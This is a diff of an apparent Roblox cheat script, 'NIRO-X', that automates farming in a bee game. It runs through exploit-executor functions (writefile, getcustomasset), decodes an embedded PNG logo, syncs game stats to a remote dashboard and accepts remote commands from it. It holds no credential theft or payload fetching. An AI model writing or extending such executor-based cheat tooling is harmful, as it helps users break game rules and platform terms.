gqAZU5GESBAgMB0gWbxKwCaJVQ4BAgQIEBgiYACYImSMQQIECAwXaBd/AqAdikVEAECBAgQOC6gADhuZAQBAgQITBdoGL8CoGFShUSAAAECBI4JKACOCdlOgAABAtMFWsavAGiZVkERIECAAIHDAgqAwz62EiBAgMB0gabxKwCaJlZYBAgQIEDgkIAC4JCObQQIECAwXaBt/AqAtqkVGAECBAgQ2C+gANhvYwsBAgQITBdoHL8CoHFyhUaAAAECBPYJKAD2yVhPgAABAtMFWsevAGidXsERIECAAIHdAgqA3S7WEiBAgMB0gebxKwCaJ1h4BAgQIEBgl4ACYOyfn5kAAAGuSURBVJeKdQQIECAwXaB9/AqA9ikWIAECBAgQuCygALhsYg0BAgQITBcYEL8CYECShUiAAAECBJ4XUAA8L+I+AQIECEwXGBG/AmBEmgVJgAABAgQuCigALnq4R4AAAQLTBYbErwAYkmhhEiBAgACBbQEFwLaGZQIECBCYLjAmfgXAmFQLlAABAgQInAsoAM4tLBEgQIDAdIFB8SsABiVbqAQIECBA4JmAAuCZhFsCBAgQmC4wKn4FwKh0C5YAAQIECDwVUAA8dfCVAAECBKYLDItfATAs4cIlQIAAAQIloAAoBZ0AAQIEpguMi18BMC7lAiZAgAABApuNAsCjgAABAgQIDBRQAAxMupAJECBAgIACwGOAAAECBKYLjIxfATAy7YImQIAAgekCCoDpjwDxEyBAYLrA0PgVAEMTL2wCBAgQmC2gAJidf9ETIEBgusDY+BUAY1MvcAIECBCYLKAAmJx9sRMgQGC6wOD4FQCDky90AgQIEJgroACYm3uREyBAYLrA6PgVAKPTL3gCBAgQmCqgAJiaeXETIEBgusDw+BUAwx8AwidAgACBmQL/AQAA//+d77n9AAAABklEQVQDANb2k9DYq4lEAAAAAElFTkSuQmCC"
+	local function decode(text)
+		local alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+		local map = {}
+		for i = 1, 64 do
+			map[string.byte(alphabet, i)] = i - 1
+		end
+		local out, acc, bits = {}, 0, 0
+		for i = 1, #text do
+			local v = map[string.byte(text, i)]
+			if v then
+				acc = acc * 64 + v
+				bits = bits + 6
+				if bits >= 8 then
+					bits = bits - 8
+					local div = 2 ^ bits
+					out[#out + 1] = string.char(math.floor(acc / div))
+					acc = acc % div
+				end
+			end
+		end
+		return table.concat(out)
+	end
+	pcall(function()
+		local getAsset = getcustomasset or getsynasset
+		writefile("niro-x_logo.png", decode(data))
+		UI.logoSheet.asset = getAsset("niro-x_logo.png")
+	end)
+end
 
 local function renderLogo(holder, size, logoIdx, animated)
 	holder:ClearAllChildren()
@@ -2212,7 +6777,6 @@ local function renderLogo(holder, size, logoIdx, animated)
 			Name = "NIRO-XV4Logo",
 			Size = UDim2.fromScale(1, 1),
 			BackgroundTransparency = 1,
-			ScaleType = Enum.ScaleType.Fit,
 			Image = UI.logoSheet.asset,
 			ImageColor3 = Utils.hex(UI.theme.tx),
 			ZIndex = holder.ZIndex + 1,
@@ -2330,7 +6894,6 @@ BgLayer = Utils.new("Frame", {
 	ZIndex = 1,
 	ClipsDescendants = true,
 }, MainWindow)
-Utils.corner(BgLayer, 20)
 
 local scanTween = nil
 ScanLine = Utils.new("Frame", {
@@ -2596,11 +7159,11 @@ bindTheme(TopLine, "BackgroundColor3", "ln")
 bindTheme(TopLine, "BackgroundTransparency", "lna")
 makeDraggable(RootFrame, TopBar)
 
-local TopLogo = Utils.new("Frame", { Position = UDim2.fromOffset(12, 7), Size = UDim2.fromOffset(46, 46), BackgroundTransparency = 1, ZIndex = 12 }, TopBar)
-registerLogo(TopLogo, 46)
+local TopLogo = Utils.new("Frame", { Position = UDim2.fromOffset(12, 7), Size = UDim2.fromOffset(32, 32), BackgroundTransparency = 1, ZIndex = 12 }, TopBar)
+registerLogo(TopLogo, 32)
 
 BrandLabel = Utils.new("TextLabel", {
-	Position = UDim2.fromOffset(66, 0),
+	Position = UDim2.fromOffset(52, 0),
 	Size = UDim2.fromOffset(140, 46),
 	BackgroundTransparency = 1,
 	Font = Enum.Font.GothamBold,
@@ -2662,7 +7225,7 @@ RestorePill = Utils.new("TextButton", {
 	ZIndex = 100,
 }, ScreenGui)
 bindTheme(RestorePill, "BackgroundColor3", "pn")
-RestorePill.BackgroundTransparency = 0.7
+RestorePill.BackgroundTransparency = 0.35
 Utils.corner(RestorePill, 8)
 local rpSt = Utils.stroke(RestorePill, accentColor(), 1, 0.3)
 bindTheme(rpSt, "Color", "am")
@@ -2688,11 +7251,11 @@ Services.TweenService:Create(rpSheenGrad, TweenInfo.new(1.8, Enum.EasingStyle.Qu
 local rpLogo = Utils.new("Frame", {
 	AnchorPoint = Vector2.new(0.5, 0.5),
 	Position = UDim2.fromScale(0.5, 0.5),
-	Size = UDim2.fromOffset(42, 42),
+	Size = UDim2.fromOffset(28, 28),
 	BackgroundTransparency = 1,
 	ZIndex = 102,
 }, RestorePill)
-registerLogo(rpLogo, 42)
+registerLogo(rpLogo, 28)
 makeDraggable(RestorePill, RestorePill)
 MinAnimOverlay = Utils.new("Frame", {
 	Name = "MinAnimOverlay",
@@ -2730,7 +7293,6 @@ local function playMinimizeAnim()
 	minAnimating = true
 	StatusWidget.Visible = Config.statusWidget
 	FPSWidget.Visible = Config.fpsMonitor
-	ConsoleWidget.Visible = Config.consoleWidget ~= false
 	local targetPos = RestorePill.Position
 	local targetCenter = UDim2.new(targetPos.X.Scale, targetPos.X.Offset + 20.5, targetPos.Y.Scale, targetPos.Y.Offset + 20.5)
 	local fit = calcFitScale()
@@ -2767,7 +7329,6 @@ local function playRestoreAnim()
 	minAnimating = true
 	StatusWidget.Visible = false
 	FPSWidget.Visible = false
-	ConsoleWidget.Visible = false
 	local startPos = RestorePill.Position
 	local startCenter = UDim2.new(startPos.X.Scale, startPos.X.Offset + 20.5, startPos.Y.Scale, startPos.Y.Offset + 20.5)
 	local fit = calcFitScale()
@@ -3014,6 +7575,22 @@ local StopAllBtn = Utils.new("TextButton", {
 bindTheme(StopAllBtn, "BackgroundColor3", "am")
 Utils.corner(StopAllBtn, 8)
 
+local function cardTexture(c)
+	for x = 0, 19 do
+		Utils.new("Frame", { Size = UDim2.new(0, 1, 1, 0), Position = UDim2.fromOffset(x * 24, 0), BackgroundColor3 = Color3.new(1, 1, 1), BackgroundTransparency = 0.93, BorderSizePixel = 0, ZIndex = c.ZIndex }, c)
+	end
+	for y = 0, 15 do
+		Utils.new("Frame", { Size = UDim2.new(1, 0, 0, 1), Position = UDim2.fromOffset(0, y * 24), BackgroundColor3 = Color3.new(1, 1, 1), BackgroundTransparency = 0.93, BorderSizePixel = 0, ZIndex = c.ZIndex }, c)
+	end
+	local glow = Utils.new("Frame", { Size = UDim2.new(1, 0, 0, 2), Position = UDim2.fromScale(0, 0), BackgroundColor3 = Color3.new(1, 1, 1), BackgroundTransparency = 0.55, BorderSizePixel = 0, ZIndex = c.ZIndex + 1 }, c)
+	NiroTrack.spawn(function()
+		while c.Parent do
+			glow.Position = UDim2.fromScale(0, 0)
+			Services.TweenService:Create(glow, TweenInfo.new(3, Enum.EasingStyle.Linear), { Position = UDim2.fromScale(0, 1) }):Play()
+			task.wait(3.2)
+		end
+	end)
+end
 local function mkCard(defaultPos, w, h)
 	local c = Utils.new("Frame", {
 		Position = defaultPos,
@@ -3030,6 +7607,7 @@ local function mkCard(defaultPos, w, h)
 	local sheen = Utils.new("Frame", { Size = UDim2.fromScale(1, 1), BackgroundColor3 = Color3.new(1, 1, 1), BackgroundTransparency = 1, BorderSizePixel = 0, ZIndex = 6 }, c)
 	local sg = Utils.new("UIGradient", { Rotation = 20, Offset = Vector2.new(-1.2, 0), Transparency = NumberSequence.new({ NumberSequenceKeypoint.new(0, 1), NumberSequenceKeypoint.new(0.45, 1), NumberSequenceKeypoint.new(0.5, 0.93), NumberSequenceKeypoint.new(0.55, 1), NumberSequenceKeypoint.new(1, 1) }) }, sheen)
 	sheen.BackgroundTransparency = 0
+	cardTexture(c)
 	NiroTrack.spawn(function()
 		while c.Parent do
 			task.wait(6 + math.random() * 4)
@@ -3104,97 +7682,28 @@ UI.SWBtn.MouseEnter:Connect(function() Services.TweenService:Create(UI.SWBtn, Tw
 UI.SWBtn.MouseLeave:Connect(function() Services.TweenService:Create(UI.SWBtn, TweenInfo.new(0.2), { BackgroundColor3 = Color3.fromRGB(236, 236, 240) }):Play() end)
 SWHoneyH = cLabel(StatusWidget, 5, 18, 40, "0", 15, true)
 SWHoneyH.TextTruncate = Enum.TextTruncate.None
-SWPerH = cLabel(StatusWidget, 46, 25, 11, "/h", 8, false)
-SWDivider = cDivider(StatusWidget, 42, SWW)
-SWSLbl = cLabel(StatusWidget, 5, 51, 7, "Total honey", 7, false)
+cLabel(StatusWidget, 46, 25, 11, "/h", 8, false)
+cDivider(StatusWidget, 42, SWW)
+cLabel(StatusWidget, 5, 51, 7, "S", 7, false)
 SWSessH = cLabel(StatusWidget, 13, 47, 42, "0", 11, true)
-SWULbl = cLabel(StatusWidget, 5, 71, 7, "Uptime", 7, false)
+cLabel(StatusWidget, 5, 71, 7, "U", 7, false)
 SWUptime = cLabel(StatusWidget, 13, 66, 42, "00:00:00", 10, true)
 
 FPSWidget = mkCard(UDim2.new(1, -SWW - 12, 0, 70 + SWSH + 6), SWW, SWHH)
-
-	ConsoleWidget = mkCard(UDim2.new(0.5, -150, 0.5, 60), 300, 210)
-	ConsoleWidget.Name = "NIRO-XConsole"
-	local conHeader = Utils.new("TextLabel", { Size = UDim2.new(1, -110, 0, 24), Position = UDim2.fromOffset(12, 6), BackgroundTransparency = 1, Font = Enum.Font.GothamBold, TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, TextColor3 = Color3.new(1, 1, 1), Text = "Console", ZIndex = 7 }, ConsoleWidget)
-	local conFilterOrder = { "All", "TASK", "INFO", "WARN", "ERROR" }
-	local conFilterIndex = 1
-	local conFilterBtn = Utils.new("TextButton", { Size = UDim2.fromOffset(74, 20), Position = UDim2.new(1, -110, 0, 8), BackgroundColor3 = Color3.fromRGB(30, 30, 36), BorderSizePixel = 0, Font = Enum.Font.Gotham, TextSize = 11, TextColor3 = Color3.new(1, 1, 1), Text = "All", ZIndex = 7 }, ConsoleWidget)
-	Utils.corner(conFilterBtn, 6)
-	local conClose = Utils.new("TextButton", { Size = UDim2.fromOffset(20, 20), Position = UDim2.new(1, -30, 0, 8), BackgroundTransparency = 1, Font = Enum.Font.GothamBold, TextSize = 14, TextColor3 = Color3.new(1, 1, 1), Text = "X", ZIndex = 7 }, ConsoleWidget)
-	local conList = Utils.new("ScrollingFrame", { Size = UDim2.new(1, -16, 1, -42), Position = UDim2.fromOffset(8, 36), BackgroundTransparency = 1, BorderSizePixel = 0, ScrollBarThickness = 3, CanvasSize = UDim2.new(0, 0, 0, 0), AutomaticCanvasSize = Enum.AutomaticSize.Y, ZIndex = 6 }, ConsoleWidget)
-	Utils.new("UIListLayout", { Padding = UDim.new(0, 2), SortOrder = Enum.SortOrder.LayoutOrder }, conList)
-	local conColors = { INFO = Color3.new(1, 1, 1), TASK = Color3.fromRGB(150, 220, 255), WARN = Color3.fromRGB(255, 200, 90), ERROR = Color3.fromRGB(255, 110, 110) }
-	local conOrder = 0
-	local function conShows(level)
-		return conFilterOrder[conFilterIndex] == "All" or conFilterOrder[conFilterIndex] == level
-	end
-	local function conAppend(entry)
-		local level = entry.level or "INFO"
-		if not conShows(level) then return end
-		conOrder = conOrder + 1
-		Utils.new("TextLabel", { LayoutOrder = conOrder, Size = UDim2.new(1, -6, 0, 0), AutomaticSize = Enum.AutomaticSize.Y, BackgroundTransparency = 1, Font = Enum.Font.Gotham, TextSize = 11, TextWrapped = true, TextXAlignment = Enum.TextXAlignment.Left, TextYAlignment = Enum.TextYAlignment.Top, TextColor3 = conColors[level] or Color3.new(1, 1, 1), Text = "[" .. tostring(entry.time) .. "] " .. level .. "  " .. tostring(entry.text), ZIndex = 7 }, conList)
-		local labels = {}
-		for _, child in ipairs(conList:GetChildren()) do
-			if child:IsA("TextLabel") then labels[#labels + 1] = child end
-		end
-		for i = 1, #labels - 200 do labels[i]:Destroy() end
-		conList.CanvasPosition = Vector2.new(0, math.huge)
-	end
-	local function conRebuild()
-		for _, child in ipairs(conList:GetChildren()) do
-			if child:IsA("TextLabel") then child:Destroy() end
-		end
-		conOrder = 0
-		for _, entry in ipairs(Logger.entries) do conAppend(entry) end
-		conFilterBtn.Text = conFilterOrder[conFilterIndex]
-	end
-	conFilterBtn.MouseButton1Click:Connect(function()
-		conFilterIndex = conFilterIndex % #conFilterOrder + 1
-		conRebuild()
-	end)
-	conClose.MouseButton1Click:Connect(function()
-		Config.consoleWidget = false
-		ConsoleWidget.Visible = false
-		saveConfig()
-	end)
-	table.insert(Logger.listeners, function(entry)
-		if entry then conAppend(entry) else conRebuild() end
-	end)
-	conRebuild()
-	makeDraggable(ConsoleWidget, conHeader)
-	ConsoleWidget.Visible = Config.consoleWidget ~= false
-	local function layoutPanels()
-		local main = RootFrame.AbsoluteSize
-		if main.X <= 0 or main.Y <= 0 then return end
-		local statusH = math.floor(main.Y * 0.45)
-		StatusWidget.Size = UDim2.fromOffset(SWW, statusH)
-		StatusWidget.Position = UDim2.new(1, -SWW - 12, 0, 70)
-		FPSWidget.Size = UDim2.fromOffset(SWW, math.floor(main.Y * 0.6))
-		FPSWidget.Position = UDim2.new(1, -SWW - 12, 0, 70 + statusH + 6)
-		ConsoleWidget.Size = UDim2.fromOffset(math.floor(main.X * 0.45), math.floor(main.Y * 0.45))
-	end
-	RootFrame:GetPropertyChangedSignal("AbsoluteSize"):Connect(layoutPanels)
-	task.spawn(function()
-		task.wait(0.3)
-		layoutPanels()
-	end)
-	layoutPanels()
 FWDotHalo, UI.FWDot = cDot(FPSWidget, 9, 10)
 UI.sparkBars = {}
 function UI.updateSpark() end
 local fwCells = { { "Cur", 15, 9, 18 }, { "Avg", 43, 9, 16 }, { "Min", 15, 33, 18 }, { "Max", 43, 33, 16 } }
 local fwLabels = { { "Cur", 4, 13, 15 }, { "Avg", 32, 13, 15 }, { "Min", 4, 37, 15 }, { "Max", 32, 37, 15 } }
-FWLabelObjs = {}
 for i, c in ipairs(fwLabels) do
-	FWLabelObjs[i] = cLabel(FPSWidget, c[2], c[3], c[4], c[1] == "Cur" and "FPS" or c[1], 7, false)
+	cLabel(FPSWidget, c[2], c[3], c[4], c[1], 7, false)
 end
-FWTitle = cLabel(FPSWidget, 0, 26, SWW, "Monitoring", 8, true)
 local vals = {}
 for i, c in ipairs(fwCells) do
 	vals[i] = cLabel(FPSWidget, c[2], c[3], c[4], "0", 10, true)
 end
 FWFps, FWAvg, FWMin, FWMax = vals[1], vals[2], vals[3], vals[4]
-FWDivider = cDivider(FPSWidget, 52, SWW)
+cDivider(FPSWidget, 52, SWW)
 UI.FWPing = cLabel(FPSWidget, 5, 57, 50, "Ping 0ms", 9, true)
 UI.FWPingAvg = cLabel(FPSWidget, 5, 71, 50, "Avg 0ms", 8, false)
 UI.FWReset = Utils.new("TextButton", {
@@ -3217,69 +7726,27 @@ UI.FWReset.MouseButton1Click:Connect(function()
 end)
 
 do
-	local MAIN_H, MAIN_W = 580, 920
-	local CARD_W = 60
-	local MON_H = math.floor(MAIN_H * 0.65 + 0.5)
-	local STATUS_H = math.floor(MAIN_H * 0.475 + 0.5)
-	local function center(o, x, y, w, h)
-		o.AnchorPoint = Vector2.new(0, 0)
-		o.Position = UDim2.fromOffset(x, y)
-		o.Size = UDim2.fromOffset(w, h)
-		o.TextXAlignment = Enum.TextXAlignment.Center
+	local function stretch(card, width, height, sx, sy)
+		for _, o in ipairs(card:GetDescendants()) do
+			if o:IsA("GuiObject") then
+				local p, s = o.Position, o.Size
+				local square = s.X.Offset == s.Y.Offset and s.X.Offset > 0
+				o.Position = UDim2.new(p.X.Scale, math.floor(p.X.Offset * sx + 0.5), p.Y.Scale, math.floor(p.Y.Offset * sy + 0.5))
+				o.Size = UDim2.new(s.X.Scale, math.floor(s.X.Offset * sx + 0.5), s.Y.Scale, math.floor(s.Y.Offset * (square and sx or sy) + 0.5))
+				if o:IsA("TextLabel") or o:IsA("TextButton") then
+					o.TextSize = math.floor(o.TextSize * sx + 0.5)
+				end
+			end
+		end
+		card.Size = UDim2.fromOffset(width, height)
 	end
-	StatusWidget.Size = UDim2.fromOffset(CARD_W, STATUS_H)
-	StatusWidget.Position = UDim2.new(1, -CARD_W - 12, 0, 70)
-	FPSWidget.Size = UDim2.fromOffset(CARD_W, MON_H)
-	FPSWidget.Position = UDim2.new(1, -2 * CARD_W - 18, 0, 70)
-
-	center(SWState, 0, 26, CARD_W, 14)
-	SWState.TextSize = 9
-	center(SWHoneyH, 0, 58, CARD_W, 22)
-	SWHoneyH.TextSize = 14
-	center(SWPerH, 0, 82, CARD_W, 12)
-	SWDivider.Position = UDim2.fromOffset(12, 106)
-	SWDivider.Size = UDim2.fromOffset(CARD_W - 24, 1)
-	center(SWSLbl, 0, 118, CARD_W, 12)
-	SWSLbl.TextSize = 8
-	center(SWSessH, 0, 132, CARD_W, 18)
-	SWSessH.TextSize = 13
-	center(SWULbl, 0, 160, CARD_W, 12)
-	SWULbl.TextSize = 8
-	center(SWUptime, 0, 174, CARD_W, 16)
-	SWUptime.TextSize = 11
-	UI.SWBtn.Position = UDim2.fromOffset(6, STATUS_H - 30)
-	UI.SWBtn.Size = UDim2.fromOffset(CARD_W - 12, 22)
-	UI.SWBtn.TextSize = 9
-	SWDotHalo.Position = UDim2.fromOffset(CARD_W / 2, 14)
-	UI.SWDot.Position = UDim2.fromOffset(CARD_W / 2, 14)
-
-	center(FWTitle, 0, 26, CARD_W, 12)
-	FWTitle.TextSize = 8
-	local rows = { { 56, 70 }, { 110, 124 }, { 164, 178 }, { 218, 232 } }
-	local labelNames = { "FPS", "Avg", "Min", "Max" }
-	local values = { FWFps, FWAvg, FWMin, FWMax }
-	for i = 1, 4 do
-		center(FWLabelObjs[i], 0, rows[i][1], CARD_W, 12)
-		FWLabelObjs[i].Text = labelNames[i]
-		FWLabelObjs[i].TextSize = 8
-		center(values[i], 0, rows[i][2], CARD_W, 18)
-		values[i].TextSize = 14
-	end
-	FWDivider.Position = UDim2.fromOffset(12, 262)
-	FWDivider.Size = UDim2.fromOffset(CARD_W - 24, 1)
-	center(UI.FWPing, 0, 272, CARD_W, 12)
-	UI.FWPing.TextSize = 8
-	center(UI.FWPingAvg, 0, 286, CARD_W, 12)
-	UI.FWPingAvg.TextSize = 8
-	FWDotHalo.Position = UDim2.fromOffset(CARD_W / 2, 14)
-	UI.FWDot.Position = UDim2.fromOffset(CARD_W / 2, 14)
-	UI.FWReset.AnchorPoint = Vector2.new(0, 0)
-	UI.FWReset.Position = UDim2.fromOffset(6, MON_H - 34)
-	UI.FWReset.Size = UDim2.fromOffset(CARD_W - 12, 24)
-	UI.FWReset.BackgroundTransparency = 0.2
-	bindTheme(UI.FWReset, "BackgroundColor3", "c2")
-	UI.FWReset.TextSize = 9
-	Utils.corner(UI.FWReset, 6)
+	local STATUS_SHRINK, MONITOR_SHRINK = 0.65, 0.6
+	local statusW, statusH = math.floor(75 * STATUS_SHRINK + 0.5), math.floor(SWSH * 2 * STATUS_SHRINK + 0.5)
+	local monitorW, monitorH = math.floor(72 * MONITOR_SHRINK + 0.5), math.floor(SWHH * 1.75 * MONITOR_SHRINK + 0.5)
+	stretch(StatusWidget, statusW, statusH, 1.25 * STATUS_SHRINK, 2 * STATUS_SHRINK)
+	stretch(FPSWidget, monitorW, monitorH, 1.2 * MONITOR_SHRINK, 1.75 * MONITOR_SHRINK)
+	StatusWidget.Position = UDim2.new(1, -statusW - 12, 0, 70)
+	FPSWidget.Position = UDim2.new(1, -monitorW - 12, 0, 70 + statusH + 6)
 end
 
 function UI.updatePing()
@@ -3294,6 +7761,10 @@ function UI.updatePing()
 	UI.FWPingAvg.Text = "Avg " .. tostring(math.floor(sum / #UI.pingSamples + 0.5)) .. "ms"
 end
 
+local function getNiroXEngine()
+	local hub = env and env["__niro-x"]
+	return hub and hub.niroXEngine or nil
+end
 
 function setRunning(v)
 	Config.running = v
@@ -3309,7 +7780,7 @@ function setRunning(v)
 	UI.SWDot.BackgroundColor3 = c
 	SWDotHalo.BackgroundColor3 = c
 	showToast(v and "Farming started" or "Farming stopped")
-	local engine = niroEngine and niroEngine() or nil
+	local engine = getNiroXEngine and getNiroXEngine() or nil
 	if engine then
 		pcall(engine.set, "autofarm.enabled", Config.autoFarm == true)
 		if v and Config.autoFarm then
@@ -3321,6 +7792,7 @@ function setRunning(v)
 		Logger.warn("[NIRO-X] Engine is still initializing; farming will start when it is ready")
 	end
 	if not v then
+		Mover.cancel()
 		Runtime.generation = Runtime.generation + 1
 		local oldPlat = workspace:FindFirstChild("niro-x_AvoidPlatform")
 		if oldPlat then pcall(function() oldPlat:Destroy() end) end
@@ -3343,7 +7815,11 @@ local FIXED_DASHBOARD_URL = "https://niro-x.onrender.com"
 function UI.cleanKey(value)
 	local raw = tostring(value or ""):gsub("[^%w_]", "")
 	raw = raw:lower()
-	return raw:match("n1ro_%x%x%x%x%x%x") or raw
+	return raw:match("n1ro_%x%x%x%x%x%x") or raw:match("mxst_%x%x%x%x%x%x") or raw:match("vytx_%x%x%x%x%x%x") or raw
+end
+
+function UI.validKey(key)
+	return key:match("^n1ro_%x%x%x%x%x%x$") ~= nil or key:match("^mxst_%x%x%x%x%x%x$") ~= nil or key:match("^vytx_%x%x%x%x%x%x$") ~= nil
 end
 
 local function dashboardBase()
@@ -3488,10 +7964,6 @@ function Actions.amuletData()
 				local function grab(t, d)
 					if type(t) ~= "table" or d > 3 then return end
 					for k, v in pairs(t) do
-						if type(k) == "string" and type(v) == "string" and k:lower():find("passive", 1, true) and v ~= "" then
-							entries.passives = entries.passives or {}
-							table.insert(entries.passives, v)
-						end
 						if type(k) == "string" then
 							if type(v) == "table" then
 								grab(v, d + 1)
@@ -3522,6 +7994,9 @@ function Actions.amuletData()
 	end
 	scan(amulets, 0)
 	for _, item in ipairs(list) do
+		if tostring(item.name):lower():find("moon", 1, true) and moonPct == 0 then
+			moonPct = 10
+		end
 	end
 	return list, moonPct
 end
@@ -3797,7 +8272,7 @@ local function remoteSetPath(path, value)
 		end
 		for i, v in ipairs(value) do old[i] = v end
 	elseif path[1] == "perf" and #path == 2 then
-		antiLagSet(leaf, value)
+		NiroX.set(leaf, value)
 	else
 		node[leaf] = value
 		if path[1] == "niroXSettings" and #path > 1 then
@@ -3818,6 +8293,14 @@ end
 
 function UI.remoteApply(cmd)
 	local id, value = cmd.target, cmd.value
+	if id == "core|craft" then
+		if type(value) ~= "table" or type(value.recipe) ~= "string" then return false, "bad craft request" end
+		local qty = math.clamp(math.floor(tonumber(value.quantity) or 1), 1, 500)
+		task.spawn(function()
+			if UI.craftOwned then UI.craftOwned(value.recipe, qty) end
+		end)
+		return true
+	end
 	if id == "core|running" then
 		if type(value) ~= "boolean" then return false, "wrong type" end
 		setRunning(value)
@@ -3918,33 +8401,10 @@ function UI.remoteTick()
 	return applied
 end
 
-function UI.blenderData()
-	local stats = Actions.statCache()
-	local state = type(stats) == "table" and stats.BlenderState
-	if type(state) ~= "table" or not state.Recipe or (tonumber(state.Count) or 0) <= 0 then
-		return nil
-	end
-	local ok, recipe = pcall(function()
-		return require(Services.ReplicatedStorage.BlenderRecipes).Get(state.Recipe)
-	end)
-	if not ok or type(recipe) ~= "table" or not tonumber(recipe.Time) then
-		return nil
-	end
-	local played = (tonumber(stats.PlaytimeAtLoad) or 0) + (tonumber(stats.OfflineProgressTime) or 0)
-	local elapsed = played + (workspace:GetServerTimeNow() - (tonumber(stats.LoadTime) or workspace:GetServerTimeNow())) - (tonumber(state.StartTime) or 0)
-	local duration = state.Count * recipe.Time
-	return {
-		item = tostring(state.Recipe),
-		done = math.floor(math.clamp(elapsed / duration, 0, 1) * state.Count),
-		total = state.Count,
-		timeLeftSec = math.floor(math.clamp(duration - elapsed, 0, duration)),
-	}
-end
-
 local function syncDashboard()
 	local key = UI.cleanKey(Config.dashboardKey)
-	if key ~= "" and not key:match("^n1ro_%x%x%x%x%x%x$") then
-		return false, "old or invalid key - generate a new n1ro_ key on the dashboard and paste it"
+	if key ~= "" and not UI.validKey(key) then
+		return false, "old or invalid key - generate a new mxst_ key on the dashboard and paste it"
 	end
 	local base = dashboardBase()
 	if key == "" then
@@ -3993,29 +8453,11 @@ local function syncDashboard()
 		pcall(function() balloonPollen = Actions.readBalloonPollen(ownBalloon) or 0 end)
 	end
 	pcall(function() blessingLeft = Actions.balloonBlessingRemaining() or 0 end)
-	if Stats.invStart == nil then
-		Stats.invStart = {}
-		for name, count in pairs(inventory or {}) do
-			Stats.invStart[name] = tonumber(count) or 0
-		end
-	end
-	local sessionItems = {}
-	for name, count in pairs(inventory or {}) do
-		local gained = (tonumber(count) or 0) - (Stats.invStart[name] or 0)
-		if gained > 0 then
-			table.insert(sessionItems, { name = name, count = gained })
-		end
-	end
-	table.sort(sessionItems, function(a, b)
-		return a.count > b.count
-	end)
 	local body = Services.HttpService:JSONEncode({
 		key = key,
 		online = true,
 		inventory = inventory,
-		sessionItems = sessionItems,
 		amulets = amuletList,
-		blender = UI.blenderData(),
 		bondBuffs = bondBuffs,
 		samples = UI.dashHist.samples,
 		longSamples = UI.dashHist.longSamples,
@@ -4101,18 +8543,30 @@ local function fetchGraphPng()
 	if base == "" or key == "" then
 		return nil, "dashboard not configured"
 	end
-	if not key:match("^n1ro_%x%x%x%x%x%x$") then
-		return nil, "old or invalid key - generate a new n1ro_ key on the dashboard and paste it"
+	if not UI.validKey(key) then
+		return nil, "old or invalid key - generate a new mxst_ key on the dashboard and paste it"
 	end
-	local res, err = httpRequest({
-		Url = base .. "/api/graph.png?key=" .. key,
-		Method = "GET",
-		Headers = { ["x-api-key"] = key, ["Accept"] = "image/png" },
-	})
+	local res, err, code
+	for attempt = 1, 3 do
+		res, err = httpRequest({
+			Url = base .. "/api/graph.png?key=" .. key,
+			Method = "GET",
+			Headers = { ["x-api-key"] = key, ["Accept"] = "image/png" },
+		})
+		code = res and (res.StatusCode or res.status_code)
+		if code == 200 then
+			break
+		end
+		if code and code >= 400 and code < 500 and code ~= 429 then
+			break
+		end
+		if attempt < 3 then
+			task.wait(2 ^ attempt)
+		end
+	end
 	if not res then
-		return nil, tostring(err)
+		return nil, "graph request failed after 3 tries: " .. tostring(err)
 	end
-	local code = res.StatusCode or res.status_code
 	if code ~= 200 then
 		return nil, "graph HTTP " .. tostring(code)
 	end
@@ -4123,7 +8577,7 @@ local function fetchGraphPng()
 	return body
 end
 
-buildMultipart = function(boundary, payloadJson, pngBytes)
+local function buildMultipart(boundary, payloadJson, pngBytes)
 	local parts = {
 		"--" .. boundary .. "\r\n",
 		'Content-Disposition: form-data; name="payload_json"\r\n',
@@ -4291,7 +8745,7 @@ local function sendWebhook(isTest, opts)
 	if not isTest and not Config.webhookEnabled then
 		return false, "webhook disabled"
 	end
-	local niroXEngine = niroEngine()
+	local niroXEngine = getNiroXEngine()
 	if not niroXEngine or type(niroXEngine.discord) ~= "table" or type(niroXEngine.discord.SendHoney) ~= "function" then
 		return false, "NIRO-X webhook sender is not available"
 	end
@@ -4626,7 +9080,7 @@ function styleSliderTrack(trk, fill, idx)
 	table.insert(UI.sliderAnim, entry)
 end
 
-refreshSliderStyles = function()
+function refreshSliderStyles()
 	table.clear(UI.sliderAnim)
 	for i = #UI.sliderTrackers, 1, -1 do
 		local st = UI.sliderTrackers[i]
@@ -4977,8 +9431,8 @@ function UI.reg(holder, label, opts, def)
 	UI.remote.byId[def.id] = def
 end
 
-NIROX_TOGGLE_VALUES = {}
-NIROX_TOGGLE_PATHS = {
+local NIROX_TOGGLE_VALUES = {}
+local NIROX_TOGGLE_PATHS = {
 	["Auto Farm"] = "autofarm.enabled",
 	["Farm Bubbles"] = "autofarm.farmbubbles",
 	["Farm Fuzz Bombs"] = "autofarm.farmfuzzbombs",
@@ -5025,7 +9479,7 @@ NIROX_TOGGLE_PATHS = {
 local function syncNiroToggleToNiroX(label, value)
 	NIROX_TOGGLE_VALUES[label] = value == true
 	local path = NIROX_TOGGLE_PATHS[label]
-	local engine = niroEngine()
+	local engine = getNiroXEngine()
 	if path and engine and type(engine.set) == "function" then
 		local ok, result = pcall(engine.set, path, value == true)
 		if not ok or result == false then
@@ -5651,8 +10105,8 @@ bindTheme(hL2, "TextColor3", "mu")
 UI.HomeHoneyH = Utils.new("TextLabel", { Position = UDim2.fromOffset(126, 98), Size = UDim2.fromOffset(120, 18), BackgroundTransparency = 1, Font = Enum.Font.GothamSemibold, TextSize = 13, TextXAlignment = Enum.TextXAlignment.Left, Text = "0", ZIndex = 4 }, hero)
 bindTheme(UI.HomeHoneyH, "TextColor3", "tx")
 
-local HomeLogo = Utils.new("Frame", { AnchorPoint = Vector2.new(1, 0.5), Position = UDim2.new(1, -14, 0.5, 0), Size = UDim2.fromOffset(112, 112), BackgroundTransparency = 1, ZIndex = 3 }, hero)
-registerLogo(HomeLogo, 112)
+local HomeLogo = Utils.new("Frame", { AnchorPoint = Vector2.new(1, 0.5), Position = UDim2.new(1, -14, 0.5, 0), Size = UDim2.fromOffset(84, 84), BackgroundTransparency = 1, ZIndex = 3 }, hero)
+registerLogo(HomeLogo, 84)
 
 local statGrid = Utils.new("Frame", { Size = UDim2.new(1, 0, 0, 226), BackgroundTransparency = 1, LayoutOrder = 2 }, homePage)
 local function homeTile(x, y, w, h, title)
@@ -5717,7 +10171,6 @@ end, true)
 
 local homeCtrlBody = select(2, makeCard(homeR, "Session Controls", false, 1))
